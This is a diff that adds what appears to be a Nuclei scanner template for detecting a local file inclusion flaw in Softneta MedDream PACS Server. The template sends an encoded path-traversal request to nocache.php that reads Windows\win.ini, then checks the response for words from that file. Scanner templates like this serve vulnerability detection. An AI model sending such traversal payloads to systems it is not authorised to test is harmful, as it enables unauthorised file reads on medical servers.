@@ -1,0 +1,32 @@
+id: sofneta-mecdream-pacs-lfi
+name: Softneta MedDream PACS Server Premium 6.7.1.1 - Local File Inclusion
+author: 0x_akoko
+severity: high
+description: Softneta MedDream PACS Server Premium 6.7.1.1 is vulnerable to local file inclusion.
+tags:
+- sofneta
+- lfi
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/45347
+- https://www.softneta.com/products/meddream-pacs-server/downloads.html
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /pacs/nocache.php?path=%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cWindows%5cwin.ini
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
